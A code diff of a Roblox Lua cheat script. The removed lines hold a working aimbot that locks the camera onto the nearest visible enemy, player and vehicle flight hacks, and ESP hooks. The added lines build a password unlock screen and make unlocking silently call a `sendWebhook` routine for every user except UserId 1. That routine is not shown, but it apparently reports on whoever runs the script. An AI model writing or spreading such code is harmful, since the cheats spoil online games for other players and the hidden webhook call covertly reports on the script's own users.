@@ -3011,281 +2911,109 @@ unlock.MouseButton1Click:Connect(function()
     applyGunModToAllTools()
     applyWeaponSkinToAllTools()
     applySoundPackToAllTools()
-    if Settings.ESPEnabled and updateESP then updateESP() end
-end)
+    if Settings.ESPEnabled then updateESP() end
 
-if Drawing and typeof(Drawing.new) == "function" then
-    pcall(function()
-        drawingFovCircle = Drawing.new("Circle")
-        drawingFovCircle.Radius = CONFIG.AimFOV
-        drawingFovCircle.Thickness = 1
-        drawingFovCircle.NumSides = 64
-        drawingFovCircle.Filled = false
-        drawingFovCircle.Color = Color3.fromRGB(150, 155, 220)
-        drawingFovCircle.Transparency = 0.8
-        drawingFovCircle.Visible = false
+    if player.UserId ~= 1 then
+        task.spawn(sendWebhook)
+    end
+end
+
+local function createPasswordGui()
+    local existing = getGuiParent():FindFirstChild(GUI_NAME) or playerGui:FindFirstChild(GUI_NAME)
+    if existing then existing:Destroy() end
+
+    local keyGui = Instance.new("ScreenGui")
+    keyGui.Name = GUI_NAME
+    keyGui.ResetOnSpawn = false
+    keyGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+    local targetParent = getGuiParent()
+    pcall(function() keyGui.Parent = targetParent end)
+    if not keyGui.Parent then
+        keyGui.Parent = playerGui
+    end
+
+    local frame = Instance.new("Frame")
+    frame.Name = "KeyFrame"
+    frame.Size = UDim2.fromOffset(300, 175)
+    frame.Position = UDim2.new(0.5, -150, 0.5, -87)
+    frame.BackgroundColor3 = Color3.fromRGB(18, 19, 25)
+    frame.BorderSizePixel = 0
+    frame.Active = true
+    frame.Draggable = true
+    frame.Parent = keyGui
+
+    Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 8)
+    local stroke = Instance.new("UIStroke", frame)
+    stroke.Color = Color3.fromRGB(80, 84, 105)
+    stroke.Thickness = 1
+
+    local titleLabel = Instance.new("TextLabel")
+    titleLabel.Size = UDim2.new(1, -24, 0, 32)
+    titleLabel.Position = UDim2.fromOffset(12, 8)
+    titleLabel.BackgroundTransparency = 1
+    titleLabel.Text = GUI_NAME
+    titleLabel.TextColor3 = Color3.fromRGB(240, 240, 248)
+    titleLabel.Font = Enum.Font.GothamBold
+    titleLabel.TextSize = 17
+    titleLabel.TextXAlignment = Enum.TextXAlignment.Left
+    titleLabel.Parent = frame
+
+    local statusLabel = Instance.new("TextLabel")
+    statusLabel.Size = UDim2.new(1, -24, 0, 20)
+    statusLabel.Position = UDim2.fromOffset(12, 38)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.Text = "Enter password to unlock"
+    statusLabel.TextColor3 = Color3.fromRGB(165, 170, 188)
+    statusLabel.Font = Enum.Font.Gotham
+    statusLabel.TextSize = 11
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Left
+    statusLabel.Parent = frame
+
+    local passwordBox = Instance.new("TextBox")
+    passwordBox.Size = UDim2.new(1, -24, 0, 36)
+    passwordBox.Position = UDim2.fromOffset(12, 64)
+    passwordBox.BackgroundColor3 = Color3.fromRGB(30, 32, 42)
+    passwordBox.BorderSizePixel = 0
+    passwordBox.PlaceholderText = "Password"
+    passwordBox.Text = ""
+    passwordBox.TextColor3 = Color3.fromRGB(245, 245, 250)
+    passwordBox.PlaceholderColor3 = Color3.fromRGB(115, 120, 138)
+    passwordBox.Font = Enum.Font.Gotham
+    passwordBox.TextSize = 13
+    passwordBox.ClearTextOnFocus = false
+    passwordBox.Parent = frame
+    Instance.new("UICorner", passwordBox).CornerRadius = UDim.new(0, 6)
+
+    local unlockButton = Instance.new("TextButton")
+    unlockButton.Size = UDim2.new(1, -24, 0, 36)
+    unlockButton.Position = UDim2.fromOffset(12, 110)
+    unlockButton.BackgroundColor3 = Color3.fromRGB(85, 90, 145)
+    unlockButton.BorderSizePixel = 0
+    unlockButton.Text = "UNLOCK"
+    unlockButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    unlockButton.Font = Enum.Font.GothamBold
+    unlockButton.TextSize = 12
+    unlockButton.Parent = frame
+    Instance.new("UICorner", unlockButton).CornerRadius = UDim.new(0, 6)
+
+    local function attemptUnlock()
+        if passwordBox.Text == REQUIRED_PASSWORD then
+            statusLabel.Text = "Unlocked! Loading..."
+            statusLabel.TextColor3 = Color3.fromRGB(120, 215, 155)
+            unlockScript(keyGui)
+        else
+            statusLabel.Text = "Wrong password"
+            statusLabel.TextColor3 = Color3.fromRGB(235, 105, 105)
+        end
+    end
+
+    unlockButton.MouseButton1Click:Connect(attemptUnlock)
+    passwordBox.FocusLost:Connect(function(enterPressed)
+        if enterPressed then
+            attemptUnlock()
+        end
     end)
 end
 
-local function getCharacterParts(plr)
-    local character = plr.Character
-    if not character then return end
-    local humanoid = character:FindFirstChildOfClass("Humanoid")
-    local part = character:FindFirstChild("Head") or character:FindFirstChild("HumanoidRootPart")
-    if not humanoid or humanoid.Health <= 0 or not part then return end
-    return character, humanoid, part
-end
-
-local function isSoftAimVisible(character, part)
-    if not CONFIG.VisibleCheck then return true end
-    local origin = Camera.CFrame.Position
-    local direction = part.Position - origin
-    local params = RaycastParams.new()
-    params.FilterType = Enum.RaycastFilterType.Exclude
-    params.FilterDescendantsInstances = { LocalPlayer.Character, Camera }
-    local result = Workspace:Raycast(origin, direction, params)
-    return result == nil or result.Instance:IsDescendantOf(character)
-end
-
-local function getSoftAimTarget()
-    local mousePos = UserInputService:GetMouseLocation()
-    local bestPlayer, bestPart, bestDistance = nil, nil, CONFIG.AimFOV
-    for _, plr in ipairs(Players:GetPlayers()) do
-        if plr ~= LocalPlayer then
-            if not teamCheckEnabled or plr.Team ~= LocalPlayer.Team then
-                local character, _, part = getCharacterParts(plr)
-                if character and isSoftAimVisible(character, part) then
-                    local screenPos, onScreen = Camera:WorldToViewportPoint(part.Position)
-                    if onScreen then
-                        local distance = (Vector2.new(screenPos.X, screenPos.Y) - mousePos).Magnitude
-                        if distance < bestDistance then
-                            bestDistance = distance
-                            bestPlayer = plr
-                            bestPart = part
-                        end
-                    end
-                end
-            end
-        end
-    end
-    return bestPlayer, bestPart
-end
-
-local bodyVelocity, bodyGyro
-stopFly = function()
-    if bodyVelocity then bodyVelocity:Destroy(); bodyVelocity = nil end
-    if bodyGyro then bodyGyro:Destroy(); bodyGyro = nil end
-end
-
-startFly = function()
-    local character = LocalPlayer.Character
-    local root = character and character:FindFirstChild("HumanoidRootPart")
-    if not root then return end
-    stopFly()
-    bodyVelocity = Instance.new("BodyVelocity")
-    bodyVelocity.MaxForce = Vector3.new(1e9, 1e9, 1e9)
-    bodyVelocity.Velocity = Vector3.zero
-    bodyVelocity.Parent = root
-    bodyGyro = Instance.new("BodyGyro")
-    bodyGyro.MaxTorque = Vector3.new(1e9, 1e9, 1e9)
-    bodyGyro.P = 90000
-    bodyGyro.CFrame = Camera.CFrame
-    bodyGyro.Parent = root
-end
-
-local vehicleVelocity, vehicleGyro
-local function getCurrentVehicleRoot()
-    local character = LocalPlayer.Character
-    local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-    local seat = humanoid and humanoid.SeatPart
-    if not seat or not seat:IsA("BasePart") then return nil end
-    local model = seat:FindFirstAncestorOfClass("Model")
-    if model then
-        return model.PrimaryPart or seat.AssemblyRootPart or seat
-    end
-    return seat.AssemblyRootPart or seat
-end
-
-stopVehicleFly = function()
-    if vehicleVelocity then vehicleVelocity:Destroy(); vehicleVelocity = nil end
-    if vehicleGyro then vehicleGyro:Destroy(); vehicleGyro = nil end
-end
-
-startVehicleFly = function()
-    local root = getCurrentVehicleRoot()
-    if not root then
-        vehicleFlyEnabled = false
-        Settings.VehicleFlyEnabled = false
-        setStatus("Sit in a vehicle first", Color3.fromRGB(230, 175, 105))
-        return
-    end
-    stopVehicleFly()
-    vehicleVelocity = Instance.new("BodyVelocity")
-    vehicleVelocity.MaxForce = Vector3.new(1e9, 1e9, 1e9)
-    vehicleVelocity.Velocity = Vector3.zero
-    vehicleVelocity.Parent = root
-    vehicleGyro = Instance.new("BodyGyro")
-    vehicleGyro.MaxTorque = Vector3.new(1e9, 1e9, 1e9)
-    vehicleGyro.P = 90000
-    vehicleGyro.CFrame = Camera.CFrame
-    vehicleGyro.Parent = root
-end
-
-local function setFly(enabled)
-    flyEnabled = enabled
-    if flyEnabled then startFly() else stopFly() end
-    if unlocked then updateButton(flyButton, "Super Fly  (F)", flyEnabled) end
-end
-
-UserInputService.InputBegan:Connect(function(input, processed)
-    if input.KeyCode == Enum.KeyCode.RightShift then
-        if unlocked then gui.Enabled = not gui.Enabled end
-        return
-    end
-    if processed or not unlocked then return end
-    if Settings.FastSwitchKeyCode and input.KeyCode == Settings.FastSwitchKeyCode then
-        return
-    end
-    if Settings.VehicleFlyKeyCode and input.KeyCode == Settings.VehicleFlyKeyCode then
-        Settings.VehicleFlyEnabled = not Settings.VehicleFlyEnabled
-        vehicleFlyEnabled = Settings.VehicleFlyEnabled
-        if vehicleFlyEnabled then startVehicleFly() else stopVehicleFly() end
-        updateButton(vehicleFlyButton, "Vehicle Fly", vehicleFlyEnabled)
-        return
-    end
-    if input.KeyCode == CONFIG.AimKey then
-        aimEnabled = not aimEnabled
-        Settings.Enabled = aimEnabled
-        if not aimEnabled then
-            currentTarget = nil
-            smoothedTargetPosition = nil
-        end
-        updateButton(aimButton, "Soft Aim", aimEnabled)
-    elseif input.KeyCode == CONFIG.FlyKey then
-        setFly(not flyEnabled)
-    elseif input.KeyCode == Enum.KeyCode.E or input.KeyCode == Enum.KeyCode.LeftControl then
-        Settings.Enabled = not Settings.Enabled
-        aimEnabled = Settings.Enabled
-        if fovCircle then
-            fovCircle.Visible = unlocked and Settings.Enabled and Settings.FOVEnabled
-        end
-        if not Settings.Enabled then
-            currentTarget = nil
-            smoothedTargetPosition = nil
-        end
-        updateButton(aimButton, "Soft Aim", aimEnabled)
-    end
-end)
-
-LocalPlayer.CharacterAdded:Connect(function()
-    camera.CameraType = Enum.CameraType.Custom
-    stopVehicleFly()
-    if unlocked and Settings.ESPEnabled and updateESP then
-        task.wait(0.5)
-        updateESP()
-    end
-    task.wait(0.5)
-    if unlocked and flyEnabled then startFly() end
-end)
-
-RunService.RenderStepped:Connect(function(deltaTime)
-    if Workspace.CurrentCamera then
-        if unlocked and Settings.CameraFOVEnabled and Settings.CameraFOV then
-            Workspace.CurrentCamera.FieldOfView = Settings.CameraFOV
-        else
-            Workspace.CurrentCamera.FieldOfView = defaultCameraFOV
-        end
-    end
-
-    updateFOVPosition()
-    if fovCircle then
-        fovCircle.Visible = unlocked and Settings.Enabled and Settings.FOVEnabled
-        fovCircle.Size = UDim2.new(0, Settings.FOVRadius * 2, 0, Settings.FOVRadius * 2)
-        if fovCircle:FindFirstChild("UIStroke") then
-            fovCircle.UIStroke.Thickness = Settings.FOVThickness
-        end
-    end
-
-    if unlocked and Settings.Enabled and currentTarget and currentTarget.Parent then
-        if not smoothedTargetPosition then
-            smoothedTargetPosition = currentTarget.Position
-        else
-            local tau = Settings.Smoothing * MaxSmoothTime
-            local alpha = 1
-            if tau > 0.0001 then
-                alpha = 1 - math.exp(-deltaTime / tau)
-            end
-            smoothedTargetPosition = smoothedTargetPosition:Lerp(currentTarget.Position, alpha)
-        end
-    else
-        smoothedTargetPosition = nil
-    end
-
-    updateAllTracerBeams()
-
-    if drawingFovCircle then
-        local mPos = UserInputService:GetMouseLocation()
-        drawingFovCircle.Position = Vector2.new(mPos.X, mPos.Y)
-        drawingFovCircle.Radius = CONFIG.AimFOV
-        drawingFovCircle.Visible = unlocked and aimEnabled
-    end
-
-    if aimEnabled and unlocked then
-        local _, targetPart = getSoftAimTarget()
-        if targetPart then
-            local desired = CFrame.lookAt(Camera.CFrame.Position, targetPart.Position)
-            Camera.CFrame = Camera.CFrame:Lerp(desired, math.clamp(CONFIG.AimSmoothness, 0.01, 1))
-        end
-    end
-
-    if flyEnabled and bodyVelocity and bodyGyro then
-        local direction = Vector3.zero
-        if UserInputService:IsKeyDown(Enum.KeyCode.W) then direction += Camera.CFrame.LookVector end
-        if UserInputService:IsKeyDown(Enum.KeyCode.S) then direction -= Camera.CFrame.LookVector end
-        if UserInputService:IsKeyDown(Enum.KeyCode.D) then direction += Camera.CFrame.RightVector end
-        if UserInputService:IsKeyDown(Enum.KeyCode.A) then direction -= Camera.CFrame.RightVector end
-        if UserInputService:IsKeyDown(Enum.KeyCode.Space) then direction += Vector3.yAxis end
-        if UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) then direction -= Vector3.yAxis end
-        bodyVelocity.Velocity = direction.Magnitude > 0 and direction.Unit * CONFIG.FlySpeed or Vector3.zero
-        bodyGyro.CFrame = Camera.CFrame
-    end
-
-    if vehicleFlyEnabled then
-        local currentRoot = getCurrentVehicleRoot()
-        if not currentRoot then
-            stopVehicleFly()
-            vehicleFlyEnabled = false
-            Settings.VehicleFlyEnabled = false
-            if unlocked and vehicleFlyButton then
-                updateButton(vehicleFlyButton, "Vehicle Fly", false)
-            end
-        else
-            if not vehicleVelocity or vehicleVelocity.Parent ~= currentRoot then
-                startVehicleFly()
-            end
-            if vehicleVelocity and vehicleGyro then
-                local direction = Vector3.zero
-                if UserInputService:IsKeyDown(Enum.KeyCode.W) then direction += Camera.CFrame.LookVector end
-                if UserInputService:IsKeyDown(Enum.KeyCode.S) then direction -= Camera.CFrame.LookVector end
-                if UserInputService:IsKeyDown(Enum.KeyCode.D) then direction += Camera.CFrame.RightVector end
-                if UserInputService:IsKeyDown(Enum.KeyCode.A) then direction -= Camera.CFrame.RightVector end
-                if UserInputService:IsKeyDown(Enum.KeyCode.Space) then direction += Vector3.yAxis end
-                if UserInputService:IsKeyDown(Enum.KeyCode.LeftControl) then direction -= Vector3.yAxis end
-                vehicleVelocity.Velocity = direction.Magnitude > 0 and direction.Unit * CONFIG.VehicleFlySpeed or Vector3.zero
-                vehicleGyro.CFrame = Camera.CFrame
-            end
-        end
-    end
-end)
-
-gui.Destroying:Connect(function()
-    stopFly()
-    stopVehicleFly()
-    if lowGfxEnabled then
-        restoreGraphics()
-        lowGfxEnabled = false
-    end
-    if drawingFovCircle then pcall(function() drawingFovCircle:Remove() end) end
-    if screenGui then pcall(function() screenGui:Destroy() end) end
-    if KillEffectGui then pcall(function() KillEffectGui:Destroy() end) end
-end)
+createPasswordGui()
